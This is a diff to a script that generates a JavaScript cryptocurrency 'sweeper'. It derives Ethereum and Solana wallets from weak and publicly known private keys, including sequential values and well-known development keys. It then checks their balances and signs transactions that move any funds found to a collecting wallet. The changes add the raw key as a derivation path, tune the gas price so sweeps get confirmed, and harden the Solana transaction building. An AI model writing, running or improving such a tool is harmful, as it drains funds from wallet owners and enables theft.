@@ -2,7 +2,7 @@
 set -euo pipefail
 
 cat > src/core.js <<'X'
-import { HDNodeWallet, formatUnits, getBytes } from 'ethers';
+import { HDNodeWallet, Wallet, formatUnits, getBytes } from 'ethers';
 import { ed25519 } from '@noble/curves/ed25519';
 import { hmac } from '@noble/hashes/hmac';
 import { sha512 } from '@noble/hashes/sha512';
@@ -60,27 +60,30 @@ export function slip10(seed, path) {
   return k;
 }
 
-// Acepta hex con o sin 0x y lo normaliza a 32 bytes exactos.
 export const hex32 = (h) => {
   const s = String(h).replace(/^0x/i, '').padStart(64, '0').slice(-64);
   if (!/^[0-9a-f]{64}$/i.test(s)) throw new Error(`semilla inválida: ${h}`);
   return '0x' + s;
 };
 
+// '@' = la clave tal cual (dirección de la clave débil)
+// 'm' = raíz HD; el resto = rutas BIP44
 export const dEvm = (sec, p) => {
-  const root = HDNodeWallet.fromSeed(getBytes(hex32(sec)));
+  const k = getBytes(hex32(sec));
+  if (p === '@') { const w = new Wallet(k); return { address: w.address, wallet: w, pk: w.privateKey }; }
+  const root = HDNodeWallet.fromSeed(k);
   const w = p === 'm' ? root : root.derivePath(p);
   return { address: w.address, wallet: w, pk: w.privateKey };
 };
 export const dSol = (sec, p) => {
-  const s = slip10(getBytes(hex32(sec)), p);
+  const k = getBytes(hex32(sec));
+  const s = p === '@' ? k : slip10(k, p);
   return { address: base58.encode(ed25519.getPublicKey(s)), seed: s };
 };
 
 const seq = (n) => Array.from({ length: n }, (_, i) => (i + 1).toString(16).padStart(64, '0'));
 
-// 32 claves secuenciales + claves de desarrollo públicas y conocidas.
-export const WEAK = [...seq(32),
+export const WEAK = [...seq(20),
   '0000000000000000000000000000000000000000000000000000000000000000',
   '4646464646464646464646464646464646464646464646464646464646464646',
   'ac0974bec39a17e36ba4a6b4d238ff944bacb478cbed5efcae784d7bf4f2ff80',
@@ -88,10 +91,8 @@ export const WEAK = [...seq(32),
   '5de4111afa1a4b94908f83103eb1f1706367c2e68ca870fc3fb9a804cdab365a',
 ].map(hex32);
 
-// 'm' = la clave raíz misma; después las rutas BIP44 estándar.
-export const PE = ['m', "m/44'/60'/0'/0/0", "m/44'/60'/0'/0/1",
-  "m/44'/60'/0'/0/2", "m/44'/60'/0'/0/3"];
-export const PS = ['m', "m/44'/501'/0'/0'", "m/44'/501'/1'/0'", "m/44'/501'/2'/0'"];
+export const PE = ['@', 'm', "m/44'/60'/0'/0/0", "m/44'/60'/0'/0/1", "m/44'/60'/0'/0/2"];
+export const PS = ['@', 'm', "m/44'/501'/0'/0'", "m/44'/501'/1'/0'"];
 
 export const corpus = (kind) => {
   const paths = kind === 'evm' ? PE : PS;
@@ -100,10 +101,16 @@ export const corpus = (kind) => {
   return out;
 };
 
-const fmt = (v, d) => { const s = formatUnits(v, d); return s.length > 13 ? s.slice(0, 13) : s; };
+const fmt = (v, d) => {
+  const s = formatUnits(v, d);
+  const [i, f] = s.split('.');
+  if (i.length > 9) return i.slice(0, 9);
+  if (!f) return i;
+  const t = f.slice(0, 8).replace(/0+$/, '');
+  return t ? `${i}.${t}` : i;
+};
 const num = (v, d) => Number(formatUnits(v, d));
 
-// La pila se re-crea sola si la purga la borró a mitad de ciclo.
 function ensurePile() {
   if (global.__PILE__) return global.__PILE__;
   if (typeof global.__PILE_INIT__ === 'function') return global.__PILE_INIT__();
@@ -135,7 +142,15 @@ export async function sweep(c, src, dest, log) {
   if (c.kind === 'evm') {
     const bal = BigInt(await rpc(c, 'eth_getBalance', [src.address, 'latest']));
     if (bal === 0n) { log.red(`0 ${c.sym} · ${src.address.slice(0,10)}… descartada`); return null; }
-    const gp = (BigInt(await rpc(c, 'eth_gasPrice', [])) * 130n) / 100n;
+
+    let gp = (BigInt(await rpc(c, 'eth_gasPrice', [])) * 130n) / 100n;
+    try {
+      const blk = await rpc(c, 'eth_getBlockByNumber', ['latest', false]);
+      const baseFee = blk?.baseFeePerGas ? BigInt(blk.baseFeePerGas) : 0n;
+      const minGp = (baseFee * 125n) / 100n + 1000000n;
+      if (gp < minGp) gp = minGp;
+    } catch (_) {}
+
     const cost = c.gl * gp;
     if (bal <= cost) { log.red(`${fmt(bal,c.dec)} ≤ gas ${fmt(cost,c.dec)} · descartada`); return null; }
     const net = bal - cost;
@@ -159,8 +174,12 @@ export async function sweep(c, src, dest, log) {
   if (net <= 0n) { log.red('neto 0 · descartada'); return null; }
   const usd = num(net, 9) * c.price;
   log.green(`HALLAZGO ${fmt(lam,9)} SOL · neto $${usd.toFixed(4)}`);
-  const bh = await rpc(c, 'getLatestBlockhash', [{ commitment: 'confirmed' }]);
-  const msg = buildSolTx(src.address, dest || pile.sol.address, net, bh.blockhash);
+
+  const bhRes = await rpc(c, 'getLatestBlockhash', [{ commitment: 'confirmed' }]);
+  const blockhash = bhRes?.value?.blockhash || bhRes?.blockhash;
+  if (!blockhash) throw new Error('sin blockhash');
+
+  const msg = buildSolTx(src.address, dest || pile.sol.address, net, blockhash);
   const sig = ed25519.sign(msg, src.seed);
   const b64 = Buffer.from(new Uint8Array([1, ...sig, ...msg])).toString('base64');
   const hash = await rpc(c, 'sendTransaction', [b64, { encoding: 'base64' }]);
